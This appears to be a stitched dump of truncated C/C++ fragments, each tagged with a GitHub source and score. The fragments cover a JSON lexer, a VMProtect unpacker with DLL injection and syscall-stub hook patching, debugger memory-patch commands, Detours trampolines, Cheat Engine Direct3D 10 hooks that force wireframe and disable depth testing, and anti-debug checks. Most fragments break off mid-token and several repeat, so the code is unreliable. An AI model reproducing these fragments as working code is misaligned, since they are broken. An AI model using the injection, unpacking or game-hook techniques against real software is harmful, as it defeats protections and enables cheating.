+        JSON_ASSERT(current == '\"');
+
+        while (true)
+        {
+            // get next character
+            switch (get())
+            {
+                // end of file while parsing string
+                case char_traits<char_type>::eof():
+                {
+                    error_message = "invalid string: missing closing quote";
+                    return token_type::parse_error;
+                }
+
+                // closing quote
+                case '\"':
+                {
+                    return token_type::value_string;
+                }
+
+                // escapes
+                case '\\':
+                {
+                    switch (get())
+                    {
+                        // quotation mar
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alsch092/ultimateanticheat (puan 945.0)
+bool scan_comment()
+    {
+        switch (get())
+        {
+            // single-line comments skip input until a newline or EOF is read
+            case '/':
+            {
+                while (true)
+                {
+                    switch (get())
+                    {
+                        case '\n':
+                        case '\r':
+                        case char_traits<char_type>::eof():
+                        case '\0':
+                            return true;
+
+                        default:
+                            break;
+                    }
+                }
+            }
+
+            // multi-line comments skip input until */ is read
+            case '*':
+            {
+                while (true)
+                {
+                    switch (get())
+                    {
+                        case char_traits<char_type>::eof():
+                        ca
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alsch092/ultimateanticheat (puan 945.0)
+token_type scan_literal(const char_type* literal_text, const std::size_t length,
+                            token_type return_type)
+    {
+        JSON_ASSERT(char_traits<char_type>::to_char_type(current) == literal_text[0]);
+        for (std::size_t i = 1; i < length; ++i)
+        {
+            if (JSON_HEDLEY_UNLIKELY(char_traits<char_type>::to_char_type(get()) != literal_text[i]))
+            {
+                error_message = "invalid literal";
+                return token_type::parse_error;
+            }
+        }
+        return return_type;
+    }
+
+    /////////////////////
+    // input management
+    /////////////////////
+
+    /// reset token_buffer; current character is beginning of token
+    void reset() noexcept
+    {
+        token_buffer.clear();
+        token_string.clear();
+        token_string.push_back(char_traits<char_type>::to_char_type(current));
+    }
+
+    /*
+    @br
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/1phirum/vm-protect-unpack (puan 909.5)
+int      proc_mem_snapshot(uint32_t pid, uint64_t lo, uint64_t hi,
+                           vmpx_mem_region_t** out, size_t* count);
+void     proc_mem_free(vmpx_mem_region_t* regions);
+
+/* armor */
+int      launch_armored(const wchar_t* exe, int armor, int wait_ms);
+int      launch_armored_ex(const wchar_t* exe, int armor, int wait_ms,
+                           const wchar_t* window_class);
+int      anti_install(void);
+int      anti_hook_count(void);
+int      anti_hook_fail_count(void);
+const char* anti_hook_name(int index);
+
+/* inject */
+int      inject_dll(uint32_t pid, const wchar_t* dll);
+int      inject_dll_base(uint32_t pid, const wchar_t* dll, uintptr_t* base_out);
+int      module_present(uint32_t pid, const wchar_t* name);
+
+/* unpack */
+#define VMPX_DUMP_MAGIC   0x4D445856u   /* "VXDM" */
+#define VMPX_DUMP_VERSION 1u
+
+typedef struct {
+    uint32_t magic;
+    uint32_t version;
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/1phirum/vm-protect-unpack (puan 909.5)
+int iat_from_live(uint32_t pid, uint64_t base, const uint8_t* file_hdr,
+                  uint64_t file_size, iat_table_t* tab);
+int iat_cast(uint32_t pid, uint64_t base, const uint8_t* file_hdr,
+             uint64_t file_size, iat_table_t* tab);
+int pe_rebuild(const uint8_t* file_hdr, uint64_t file_size, uint64_t live_base,
+               uint32_t entry_rva, int clean_data, const char* dump_path,
+               const char* out_path, const iat_table_t* tab);
+
+/* util */
+void     enable_debug_privilege(void);
+int      parse_hex_bytes(const char* s, uint8_t* out, size_t cap, size_t* outlen);
+const char* arg_get(int argc, char** argv, const char* key);
+int      arg_has(int argc, char** argv, const char* key);
+uint64_t arg_num(int argc, char** argv, const char* key, uint64_t dflt);
+int      resolve_target(const char* override_path, wchar_t* out, size_t cap);
+int      resolve_pid(int argc, c
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/1phirum/vm-protect-unpack (puan 909.5)
+int iat_cast(uint32_t pid, uint64_t base, const uint8_t* file_hdr,
+             uint64_t file_size, iat_table_t* tab);
+int pe_rebuild(const uint8_t* file_hdr, uint64_t file_size, uint64_t live_base,
+               uint32_t entry_rva, int clean_data, const char* dump_path,
+               const char* out_path, const iat_table_t* tab);
+
+/* util */
+void     enable_debug_privilege(void);
+int      parse_hex_bytes(const char* s, uint8_t* out, size_t cap, size_t* outlen);
+const char* arg_get(int argc, char** argv, const char* key);
+int      arg_has(int argc, char** argv, const char* key);
+uint64_t arg_num(int argc, char** argv, const char* key, uint64_t dflt);
+int      resolve_target(const char* override_path, wchar_t* out, size_t cap);
+int      resolve_pid(int argc, char** argv, uint32_t* pid_out);
+
+/* commands - one verb per file, main.c only dispatches */
+int cmd_info(int argc, char** argv);
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/1phirum/vm-protect-unpack (puan 909.5)
+int anti_hook_patch(void* target, void* handler, void** thunk_out) {
+    if (!target || !handler || !thunk_out) return -1;
+    *thunk_out = NULL;
+
+    uint8_t* fn = (uint8_t*)target;
+    if (fn[0] != 0xB8) return -1;                  /* not a mov eax,ssn stub */
+
+    void* thunk = VirtualAlloc(NULL, THUNK_ALLOC, MEM_COMMIT | MEM_RESERVE,
+                               PAGE_EXECUTE_READWRITE);
+    if (!thunk) return -1;
+    memcpy(thunk, fn, THUNK_HEAD_COPY);
+    *thunk_out = thunk;                            /* live before the patch */
+
+    DWORD old = 0;
+    if (!VirtualProtect(fn, 8, PAGE_EXECUTE_READWRITE, &old)) {
+        VirtualFree(thunk, 0, MEM_RELEASE);
+        *thunk_out = NULL;
+        return -1;
+    }
+
+    intptr_t delta = (intptr_t)handler - (intptr_t)(fn + 5);
+    if (delta < INT32_MIN || delta > INT32_MAX) {
+        VirtualProtect(fn, 8, old, &old);
+        VirtualFree(thun
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/1phirum/vm-protect-unpack (puan 909.5)
+int anti_hook_count(void) {
+    return g_ok;
+}
+
+int anti_hook_fail_count(void) {
+    return ANTI_HOOK_COUNT - g_ok;
+}
+
+const char* anti_hook_name(int index) {
+    if (index < 0 || index >= ANTI_HOOK_COUNT || !g_thunk[index]) return "";
+    return HOOKS[index].short_name;
+}
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/1phirum/vm-protect-unpack (puan 909.5)
+int anti_hook_fail_count(void) {
+    return ANTI_HOOK_COUNT - g_ok;
+}
+
+const char* anti_hook_name(int index) {
+    if (index < 0 || index >= ANTI_HOOK_COUNT || !g_thunk[index]) return "";
+    return HOOKS[index].short_name;
+}
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/a-new/aidbg (puan 892.0)
+static CmdResult patch_list(Engine& e) {
+    auto all = e.patches.all();
+    Json arr = Json::arr();
+    std::string t = fmt("%-4s %-18s %-10s %-5s %s\n", "id", "module", "rva", "size",
+                        "original -> patched");
+    t += std::string(78, '-') + "\n";
+    for (auto& p : all) {
+        Json j = Json::obj();
+        j.set_u("id", p.id);
+        j.set_str("module", p.module);
+        j.set_hex("rva", p.rva);
+        j.set_str("original", bytes_to_hex(p.original));
+        j.set_str("patched", bytes_to_hex(p.patched));
+        arr.push(std::move(j));
+        t += fmt("%-4d %-18s %-10s %-5llu %s -> %s\n", p.id, p.module.c_str(),
+                 hex8(p.rva).c_str(), (unsigned long long)p.original.size(),
+                 bytes_to_hex(p.original).c_str(), bytes_to_hex(p.patched).c_str());
+    }
+    if (all.empty()) t += "(no patches recorded)\n";
+    Json d = Json::obj();
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/a-new/aidbg (puan 892.0)
+static CmdResult patch_undo(Engine& e, const std::vector<std::string>& a) {
+    if (a.size() < 2) return fail("bad_args", "patch undo <id|*>");
+    if (!e.active()) return fail("no_target", "no active target - use 'run' or 'attach'");
+    if (!e.is_paused()) return fail("not_paused", "target is not paused");
+
+    // work on copies: removing a record must not dangle what is left to do
+    std::vector<PatchRecord> targets;
+    if (a[1] == "*") {
+        targets = e.patches.all();
+        if (targets.empty()) return fail("no_patches", "no patches recorded");
+    } else {
+        uint64_t id = 0;
+        if (!parse_u64(a[1], id)) return fail("bad_args", "invalid patch id");
+        const PatchRecord* p = e.patches.find((int)id);
+        if (!p) return fail("unknown_patch", "no patch with id " + a[1]);
+        targets.push_back(*p);
+    }
+
+    // validate every module up front so a restore ne
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/a-new/aidbg (puan 892.0)
+static CmdResult patch_file_cmd(Engine& e, const std::vector<std::string>& a) {
+    if (a.size() < 2) return fail("bad_args", "patch file <out> [orig=<path>]");
+    if (e.patches.count() == 0) return fail("no_patches", "no patches recorded");
+
+    // one module at a time: the output is a copy of a single input file
+    std::vector<const PatchRecord*> recs;
+    std::string perr;
+    if (!e.patches.by_module("", recs, perr)) return fail("bad_args", perr);
+
+    std::string out = a[1];
+    std::string orig_arg;
+    for (size_t i = 2; i < a.size(); i++)
+        if (a[i].rfind("orig=", 0) == 0) orig_arg = a[i].substr(5);
+
+    const std::string& module = recs.front()->module;
+    std::string src = orig_arg;
+    if (src.empty()) {
+        const ModuleInfo* m = module_by_name(e, module);
+        if (m) {
+            src = m->path;
+        } else {
+            return fail("bad_args", module + " is
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/a-new/aidbg (puan 892.0)
+CmdResult cmd_patch(Engine& e, CliConfig&, const std::vector<std::string>& a) {
+    std::string sub = a.empty() ? "list" : to_lower(a[0]);
+    if (sub == "list") return patch_list(e);
+    if (sub == "undo") return patch_undo(e, a);
+    if (sub == "clear") {
+        size_t n = e.patches.count();
+        e.patches.clear();
+        Json d = Json::obj();
+        d.set_u("dropped", n);
+        return ok(d, fmt("%zu patch record(s) dropped (memory untouched)\n", n));
+    }
+    if (sub == "file") return patch_file_cmd(e, a);
+    return do_write(e, a, "patch <addr> <hexbytes> | patch list|undo|clear|file");
+}
+
+CmdResult cmd_search(Engine& e, CliConfig&, const std::vector<std::string>& a) {
+    if (!need_args(a, 3, "search <start> <end> <pattern> [max=N]"))
+        return fail("bad_args", "search <start> <end> <pattern> [max=N]");
+    uint64_t start = 0, end = 0;
+    CmdResult dummy;
+    if (!res
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/a-new/aidbg (puan 892.0)
+CmdResult cmd_protect(Engine& e, CliConfig&, const std::vector<std::string>& a) {
+    if (!need_args(a, 3, "protect <addr> <size> <r|w|x|rw|rx|wx|rwx>"))
+        return fail("bad_args", "protect <addr> <size> <r|w|x|...>");
+    uint64_t addr = 0, size = 0;
+    CmdResult dummy;
+    if (!resolve(e, a[0], addr, dummy)) return dummy;
+    if (!parse_u64(a[1], size) || size == 0) return fail("bad_args", "invalid size");
+    std::string m = to_lower(a[2]);
+    bool r = m.find('r') != std::string::npos;
+    bool w = m.find('w') != std::string::npos;
+    bool x = m.find('x') != std::string::npos;
+    DWORD prot = PAGE_NOACCESS;
+    if (x && w)
+        prot = PAGE_EXECUTE_READWRITE;
+    else if (x && r)
+        prot = PAGE_EXECUTE_READ;
+    else if (x)
+        prot = PAGE_EXECUTE;
+    else if (w)
+        prot = PAGE_READWRITE;
+    else if (r)
+        prot = PAGE_READONLY;
+    DWORD old = 0;
+    st
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/a-new/aidbg (puan 892.0)
+CmdResult cmd_snapshot(Engine& e, CliConfig&, const std::vector<std::string>& a) {
+    std::string action = a.empty() ? "list" : to_lower(a[0]);
+    std::string arg = a.size() > 1 ? join_from(a, 1) : std::string();
+    std::string err;
+
+    if (action == "save") {
+        if (!e.snapshot_save(arg, err)) return fail("snapshot_failed", err);
+        Json d = Json::obj();
+        d.set_str("name", arg);
+        d.set_u("count", e.snaps.count());
+        d.set_u("stored_bytes", e.snaps.stored_bytes());
+        return ok(d, fmt("snapshot saved (%zu total, %zu KB stored)\n", e.snaps.count(),
+                         e.snaps.stored_bytes() / 1024));
+    }
+    if (action == "restore") {
+        if (!e.snapshot_restore(arg, err)) return fail("restore_failed", err);
+        Json d = Json::obj();
+        d.set_str("rip", e.session_meta().rip);
+        d.set_u("snapshots", e.snaps.count());
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alishe3a/vortexac (puan 872.0)
+static bool detour_is_imported(PBYTE pbCode, PBYTE pbAddress)
+{
+    MEMORY_BASIC_INFORMATION mbi;
+    VirtualQuery((PVOID)pbCode, &mbi, sizeof(mbi));
+    __try {
+        PIMAGE_DOS_HEADER pDosHeader = (PIMAGE_DOS_HEADER)mbi.AllocationBase;
+        if (pDosHeader->e_magic != IMAGE_DOS_SIGNATURE) {
+            return false;
+        }
+
+        PIMAGE_NT_HEADERS pNtHeader = (PIMAGE_NT_HEADERS)((PBYTE)pDosHeader +
+                                                          pDosHeader->e_lfanew);
+        if (pNtHeader->Signature != IMAGE_NT_SIGNATURE) {
+            return false;
+        }
+
+        if (pbAddress >= ((PBYTE)pDosHeader +
+                          pNtHeader->OptionalHeader
+                          .DataDirectory[IMAGE_DIRECTORY_ENTRY_IAT].VirtualAddress) &&
+            pbAddress < ((PBYTE)pDosHeader +
+                         pNtHeader->OptionalHeader
+                         .Data
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alishe3a/vortexac (puan 872.0)
+inline ULONG_PTR detour_2gb_below(ULONG_PTR address)
+{
+    return (address > (ULONG_PTR)0x7ff80000) ? address - 0x7ff80000 : 0x80000;
+}
+
+inline ULONG_PTR detour_2gb_above(ULONG_PTR address)
+{
+#if defined(DETOURS_64BIT)
+    return (address < (ULONG_PTR)0xffffffff80000000) ? address + 0x7ff80000 : (ULONG_PTR)0xfffffffffff80000;
+#else
+    return (address < (ULONG_PTR)0x80000000) ? address + 0x7ff80000 : (ULONG_PTR)0xfff80000;
+#endif
+}
+
+///////////////////////////////////////////////////////////////////////// X86.
+//
+#ifdef DETOURS_X86
+
+struct _DETOUR_TRAMPOLINE
+{
+    BYTE            rbCode[30];     // target code + jmp to pbRemain
+    BYTE            cbCode;         // size of moved target code.
+    BYTE            cbCodeBreak;    // padding to make debugging easier.
+    BYTE            rbRestore[22];  // original target code.
+    BYTE            cbRestore;      // size of original target c
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alishe3a/vortexac (puan 872.0)
+inline ULONG_PTR detour_2gb_above(ULONG_PTR address)
+{
+#if defined(DETOURS_64BIT)
+    return (address < (ULONG_PTR)0xffffffff80000000) ? address + 0x7ff80000 : (ULONG_PTR)0xfffffffffff80000;
+#else
+    return (address < (ULONG_PTR)0x80000000) ? address + 0x7ff80000 : (ULONG_PTR)0xfff80000;
+#endif
+}
+
+///////////////////////////////////////////////////////////////////////// X86.
+//
+#ifdef DETOURS_X86
+
+struct _DETOUR_TRAMPOLINE
+{
+    BYTE            rbCode[30];     // target code + jmp to pbRemain
+    BYTE            cbCode;         // size of moved target code.
+    BYTE            cbCodeBreak;    // padding to make debugging easier.
+    BYTE            rbRestore[22];  // original target code.
+    BYTE            cbRestore;      // size of original target code.
+    BYTE            cbRestoreBreak; // padding to make debugging easier.
+    _DETOUR_ALIGN   rAlign[8];      // instruction alignmen
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alishe3a/vortexac (puan 872.0)
+inline PBYTE detour_gen_jmp_immediate(PBYTE pbCode, PBYTE pbJmpVal)
+{
+    PBYTE pbJmpSrc = pbCode + 5;
+    *pbCode++ = 0xE9;   // jmp +imm32
+    *((INT32*&)pbCode)++ = (INT32)(pbJmpVal - pbJmpSrc);
+    return pbCode;
+}
+
+inline PBYTE detour_gen_jmp_indirect(PBYTE pbCode, PBYTE *ppbJmpVal)
+{
+    *pbCode++ = 0xff;   // jmp [+imm32]
+    *pbCode++ = 0x25;
+    *((INT32*&)pbCode)++ = (INT32)((PBYTE)ppbJmpVal);
+    return pbCode;
+}
+
+inline PBYTE detour_gen_brk(PBYTE pbCode, PBYTE pbLimit)
+{
+    while (pbCode < pbLimit) {
+        *pbCode++ = 0xcc;   // brk;
+    }
+    return pbCode;
+}
+
+inline PBYTE detour_skip_jmp(PBYTE pbCode, PVOID *ppGlobals)
+{
+    if (pbCode == NULL) {
+        return NULL;
+    }
+    if (ppGlobals != NULL) {
+        *ppGlobals = NULL;
+    }
+
+    // First, skip over the import vector if there is one.
+    if (pbCode[0] == 0xff && pbCode[1] == 0x25) {   // jmp [imm32]
+        // L
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alishe3a/vortexac (puan 872.0)
+inline PBYTE detour_gen_jmp_indirect(PBYTE pbCode, PBYTE *ppbJmpVal)
+{
+    *pbCode++ = 0xff;   // jmp [+imm32]
+    *pbCode++ = 0x25;
+    *((INT32*&)pbCode)++ = (INT32)((PBYTE)ppbJmpVal);
+    return pbCode;
+}
+
+inline PBYTE detour_gen_brk(PBYTE pbCode, PBYTE pbLimit)
+{
+    while (pbCode < pbLimit) {
+        *pbCode++ = 0xcc;   // brk;
+    }
+    return pbCode;
+}
+
+inline PBYTE detour_skip_jmp(PBYTE pbCode, PVOID *ppGlobals)
+{
+    if (pbCode == NULL) {
+        return NULL;
+    }
+    if (ppGlobals != NULL) {
+        *ppGlobals = NULL;
+    }
+
+    // First, skip over the import vector if there is one.
+    if (pbCode[0] == 0xff && pbCode[1] == 0x25) {   // jmp [imm32]
+        // Looks like an import alias jump, then get the code it points to.
+        PBYTE pbTarget = *(UNALIGNED PBYTE *)&pbCode[2];
+        if (detour_is_imported(pbCode, pbTarget)) {
+            PBYTE pbNew = *(UNALIGNED PBYTE *)p
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/alishe3a/vortexac (puan 872.0)
+inline PBYTE detour_gen_brk(PBYTE pbCode, PBYTE pbLimit)
+{
+    while (pbCode < pbLimit) {
+        *pbCode++ = 0xcc;   // brk;
+    }
+    return pbCode;
+}
+
+inline PBYTE detour_skip_jmp(PBYTE pbCode, PVOID *ppGlobals)
+{
+    if (pbCode == NULL) {
+        return NULL;
+    }
+    if (ppGlobals != NULL) {
+        *ppGlobals = NULL;
+    }
+
+    // First, skip over the import vector if there is one.
+    if (pbCode[0] == 0xff && pbCode[1] == 0x25) {   // jmp [imm32]
+        // Looks like an import alias jump, then get the code it points to.
+        PBYTE pbTarget = *(UNALIGNED PBYTE *)&pbCode[2];
+        if (detour_is_imported(pbCode, pbTarget)) {
+            PBYTE pbNew = *(UNALIGNED PBYTE *)pbTarget;
+            DETOUR_TRACE(("%p->%p: skipped over import table.\n", pbCode, pbNew));
+            pbCode = pbNew;
+        }
+    }
+
+    // Then, skip over a patch jump
+    if (pbCode[0] == 0xeb) {   // jm
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/akheon23/cheat-engine (puan 861.0)
+void __stdcall D3D10Hook_SwapChain_ResizeBuffers_imp(IDXGISwapChain *swapchain, ID3D10Device *device, PD3DHookShared s)
+{
+	//release all buffers
+	DXMessD3D10Handler *currentDevice=D3D10devices[device];
+	if (currentDevice)
+	{
+		D3D10devices[device]=NULL;
+		lastdevice=NULL;
+
+		device->ClearState();
+		delete(currentDevice);
+	}
+
+	
+
+}
+
+void __stdcall D3D10Hook_SwapChain_Present_imp(IDXGISwapChain *swapchain, ID3D10Device *device, PD3DHookShared s)
+{
+	//look up the controller class for this device
+	DXMessD3D10Handler *currentDevice=D3D10devices[device];
+
+		
+
+	
+	if (currentDevice==NULL)
+	{
+		currentDevice=new DXMessD3D10Handler(device, swapchain, s);//create a new devicehandler
+		D3D10devices[device]=currentDevice;
+		shared=s;
+	}
+	insidehook=1; //tell the draw hooks not to mess with the following draw operations
+
+	lastdevice=currentDevice;
+
+	currentDevice->Ren
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/akheon23/cheat-engine (puan 861.0)
+void __stdcall D3D10Hook_SwapChain_Present_imp(IDXGISwapChain *swapchain, ID3D10Device *device, PD3DHookShared s)
+{
+	//look up the controller class for this device
+	DXMessD3D10Handler *currentDevice=D3D10devices[device];
+
+		
+
+	
+	if (currentDevice==NULL)
+	{
+		currentDevice=new DXMessD3D10Handler(device, swapchain, s);//create a new devicehandler
+		D3D10devices[device]=currentDevice;
+		shared=s;
+	}
+	insidehook=1; //tell the draw hooks not to mess with the following draw operations
+
+	lastdevice=currentDevice;
+
+	currentDevice->RenderOverlay();	
+	insidehook=0;
+
+	//check if a snapshot key is down
+
+	if (currentDevice->makeSnapshot) //possible threading issue if more than one render device
+	{
+		//notify CE that all render operations have completed
+		shared->snapshotcount=currentDevice->snapshotCounter;
+		shared->canDoSnapshot=0;
+		SetEvent((HANDLE)shared->snapshotDone
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/akheon23/cheat-engine (puan 861.0)
+HRESULT __stdcall D3D10Hook_DrawIndexed_imp(D3D10_DRAWINDEXED_ORIGINAL originalfunction, ID3D10Device *device, UINT IndexCount, UINT StartIndexLocation, INT BaseVertexLocation)	
+{	
+	if (((shared) && ((shared->wireframe) || (shared->disabledzbuffer) || (makeSnapshot) ) && (insidehook==0)))
+	{
+		//setup for wireframe and/or zbuffer
+		HRESULT hr;
+		DXMessD3D10Handler *currentDevice=D3D10devices[device];
+
+		if (currentDevice==NULL) //this can happen in some situations when there is a layer inbetween
+		{
+			currentDevice=lastdevice;			
+		}
+	
+		
+
+		if (currentDevice)
+		{
+			ID3D10DepthStencilState *oldDepthStencilState;
+			ID3D10RasterizerState *oldRasterizerState;			
+			UINT stencilref;
+
+
+			currentDevice->dev->OMGetDepthStencilState(&oldDepthStencilState, &stencilref);
+			currentDevice->dev->RSGetState(&oldRasterizerState);
+
+			if (shared->wireframe)
+				currentDevi
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/akheon23/cheat-engine (puan 861.0)
+HRESULT __stdcall D3D10Hook_Draw_imp(D3D10_DRAW_ORIGINAL originalfunction, ID3D10Device *device, UINT VertexCount, UINT StartVertexLocation)
+{	
+	if (((shared) && ((shared->wireframe) || (shared->disabledzbuffer) || (makeSnapshot) ) && (insidehook==0)))
+	{
+		//setup for wireframe and/or zbuffer
+		HRESULT hr;
+		DXMessD3D10Handler *currentDevice=D3D10devices[device];
+
+		if (currentDevice==NULL) //this can happen in some situations when there is a layer inbetween
+		{
+			currentDevice=lastdevice;			
+		}
+
+
+		if (currentDevice)
+		{
+			ID3D10DepthStencilState *oldDepthStencilState;
+			ID3D10RasterizerState *oldRasterizerState;
+			UINT stencilref;
+
+			currentDevice->dev->OMGetDepthStencilState(&oldDepthStencilState,&stencilref);
+			currentDevice->dev->RSGetState(&oldRasterizerState);
+
+			if (shared->wireframe)
+				currentDevice->dev->RSSetState(currentDevice->pWireframeRas
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/akheon23/cheat-engine (puan 861.0)
+HRESULT __stdcall D3D10Hook_DrawIndexedInstanced_imp(D3D10_DRAWINDEXEDINSTANCED_ORIGINAL originalfunction, ID3D10Device *device, UINT IndexCountPerInstance, UINT InstanceCount, UINT StartIndexLocation, INT BaseVertexLocation, UINT StartInstanceLocation)
+{	
+	if (((shared) && ((shared->wireframe) || (shared->disabledzbuffer) || (makeSnapshot) ) && (insidehook==0)))
+	{
+		//setup for wireframe and/or zbuffer
+		HRESULT hr;
+		DXMessD3D10Handler *currentDevice=D3D10devices[device];
+
+		if (currentDevice==NULL) //this can happen in some situations when there is a layer inbetween
+		{
+			currentDevice=lastdevice;	
+		}
+
+		if (currentDevice)
+		{
+			ID3D10DepthStencilState *oldDepthStencilState;
+			ID3D10RasterizerState *oldRasterizerState;
+			UINT stencilref=0;
+
+			currentDevice->dev->OMGetDepthStencilState(&oldDepthStencilState, &stencilref);
+			currentDevice->dev->RSGetState(&ol
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/akheon23/cheat-engine (puan 861.0)
+HRESULT __stdcall D3D10Hook_DrawInstanced_imp(D3D10_DRAWINSTANCED_ORIGINAL originalfunction, ID3D10Device *device, UINT VertexCountPerInstance, UINT InstanceCount, UINT StartVertexLocation, UINT StartInstanceLocation)
+{	
+	if (((shared) && ((shared->wireframe) || (shared->disabledzbuffer) || (makeSnapshot) ) && (insidehook==0)))
+	{
+		//setup for wireframe and/or zbuffer
+		HRESULT hr;
+		DXMessD3D10Handler *currentDevice=D3D10devices[device];
+
+		if (currentDevice==NULL) //this can happen in some situations when there is a layer inbetween
+		{
+			currentDevice=lastdevice;	
+		}
+
+		if (currentDevice)
+		{
+			ID3D10DepthStencilState *oldDepthStencilState;
+			ID3D10RasterizerState *oldRasterizerState;
+			UINT stencilref=0;
+
+			currentDevice->dev->OMGetDepthStencilState(&oldDepthStencilState,&stencilref);
+			currentDevice->dev->RSGetState(&oldRasterizerState);
+
+			if (shared->
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/arihantsingh007/rt-protect (puan 857.5)
+bool CheckDirectPebDebugFlags() {
+#if defined(_M_X64) || defined(__x86_64__)
+  const unsigned char* pPeb = nullptr;
+#if defined(_MSC_VER)
+  pPeb = reinterpret_cast<const unsigned char*>(__readgsqword(0x60));
+#elif defined(__GNUC__) || defined(__clang__)
+  __asm__ __volatile__("movq %%gs:0x60, %0" : "=r"(pPeb));
+#endif
+  if (!pPeb) return false;
+
+  // BeingDebugged flag is located at offset 0x02 in PEB
+  if (pPeb[2] != 0) return true;
+
+  // NtGlobalFlag is located at offset 0xBC in 64-bit PEB
+  // Flags: FLG_HEAP_ENABLE_TAIL_CHECK (0x10) | FLG_HEAP_ENABLE_FREE_CHECK (0x20) | FLG_HEAP_VALIDATE_PARAMETERS (0x40)
+  std::uint32_t ntGlobalFlag = *reinterpret_cast<const std::uint32_t*>(pPeb + 0xBC);
+  if ((ntGlobalFlag & 0x70) == 0x70) return true;
+
+#elif defined(_M_IX86) || defined(__i386__)
+  const unsigned char* pPeb = nullptr;
+#if defined(_MSC_VER)
+  pPeb = reinterpret_cast<const unsigned c
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/arihantsingh007/rt-protect (puan 857.5)
+bool CheckNtQueryProcessDebug() {
+  typedef NTSTATUS(NTAPI *pfnNtQueryInformationProcess)(
+      HANDLE ProcessHandle,
+      ULONG ProcessInformationClass,
+      PVOID ProcessInformation,
+      ULONG ProcessInformationLength,
+      PULONG ReturnLength);
+
+  void* hNtdll = GetLoadedModuleBaseByHash(kHashNtdll);
+  if (!hNtdll) return false;
+
+  auto fnNtQuery = reinterpret_cast<pfnNtQueryInformationProcess>(
+      ResolveExportByHash(hNtdll, kHashNtQueryInformationProcess));
+  if (!fnNtQuery) return false;
+
+  // ProcessDebugPort = 7
+  DWORD_PTR debug_port = 0;
+  NTSTATUS status = fnNtQuery(::GetCurrentProcess(), 7, &debug_port, sizeof(debug_port), nullptr);
+  if (status == 0 && debug_port != 0) return true;
+
+  // ProcessDebugObjectHandle = 30
+  HANDLE debug_obj = nullptr;
+  status = fnNtQuery(::GetCurrentProcess(), 30, &debug_obj, sizeof(debug_obj), nullptr);
+  if (status == 0 && debug_obj !
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/arihantsingh007/rt-protect (puan 857.5)
+static bool ScanProcessThreadsForHardwareBreakpoints() {
+  DWORD pid = ::GetCurrentProcessId();
+  DWORD self_tid = ::GetCurrentThreadId();
+  HANDLE snap = ::CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+  if (snap == INVALID_HANDLE_VALUE) {
+    return false;
+  }
+  THREADENTRY32 te{};
+  te.dwSize = sizeof(te);
+  bool found = false;
+  if (::Thread32First(snap, &te)) {
+    do {
+      if (te.th32OwnerProcessID == pid && te.th32ThreadID != self_tid) {
+        HANDLE th = ::OpenThread(THREAD_GET_CONTEXT | THREAD_SUSPEND_RESUME, FALSE, te.th32ThreadID);
+        if (th) {
+          if (::SuspendThread(th) != static_cast<DWORD>(-1)) {
+            alignas(16) CONTEXT ctx{};
+            ctx.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+            if (::GetThreadContext(th, &ctx)) {
+              if (ctx.Dr0 != 0 || ctx.Dr1 != 0 || ctx.Dr2 != 0 || ctx.Dr3 != 0) {
+                found = true;
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/arihantsingh007/rt-protect (puan 857.5)
+bool IsHardwareBreakpointDetected() {
+  return g_hw_bp_detected.load(std::memory_order_relaxed);
+}
+
+bool CheckDebuggerPresent() {
+  // 1. Direct unhookable PEB inspection
+  if (CheckDirectPebDebugFlags()) return true;
+
+  // 2. Direct NT kernel query via NtQueryInformationProcess
+  if (CheckNtQueryProcessDebug()) return true;
+
+  // 3. Dynamic hashed API check (eliminates static IAT entry)
+  typedef BOOL (WINAPI *pfnIsDebuggerPresent)();
+  auto fnIsDebuggerPresent = ResolveApi<pfnIsDebuggerPresent>(kHashKernel32, kHashIsDebuggerPresent);
+  if (!fnIsDebuggerPresent) {
+    fnIsDebuggerPresent = ResolveApi<pfnIsDebuggerPresent>(kHashKernelBase, kHashIsDebuggerPresent);
+  }
+  if (fnIsDebuggerPresent && fnIsDebuggerPresent() != 0) {
+    return true;
+  }
+  return false;
+}
+
+bool CheckRemoteDebugger() {
+  typedef BOOL (WINAPI *pfnCheckRemoteDebuggerPresent)(HANDLE, PBOOL);
+  auto fnCheckRemoteDebu
+
+// ------------------------------------------------------------------
+// KAYNAK: github.com/arihantsingh007/rt-protect (puan 857.5)
+bool CheckDebuggerPresent() {
+  // 1. Direct unhookable PEB inspection
+  if (CheckDirectPebDebugFlags()) return true;
+
+  // 2. Direct NT kernel query via NtQueryInformationProcess
+  if (CheckNtQueryProcessDebug()) return true;
+
+  // 3. Dynamic hashed API check (eliminates static IAT entry)
+  typedef BOOL (WINAPI *pfnIsDebuggerPresent)();
+  auto fnIsDebuggerPresent = ResolveApi<pfnIsDebuggerPresent>(kHashKernel32, kHashIsDebuggerPresent);
+  if (!fnIsDebuggerPresent) {
+    fnIsDebuggerPresent = ResolveApi<pfnIsDebuggerPresent>(kHashKernelBase, kHashIsDebuggerPresent);
+  }
